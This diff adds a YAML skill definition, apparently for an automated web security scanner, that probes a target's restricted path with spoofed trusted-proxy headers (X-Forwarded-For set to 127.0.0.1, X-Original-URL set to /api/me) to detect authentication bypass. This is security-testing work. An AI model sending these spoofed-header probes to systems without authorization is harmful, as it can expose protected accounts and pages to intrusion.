@@ -1,0 +1,46 @@
+# A skill that runs: auth-bypass-me-proxy-headers, produced by the skill compiler.
+#
+# note: refuses to claim bypass without an authenticated-shaped response.
+name: auth-bypass-me-proxy-headers
+version: 1
+domain: web
+description: Probes /api/me with spoofed trusted-proxy headers for auth trust misuse.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: xff
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      x-forwarded-for: 127.0.0.1
+- id: orig
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      x-original-url: /api/me
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-auth-bypass-me-proxy-headers
+  severity: high
+notes: 'note: refuses to claim bypass without an authenticated-shaped response.'
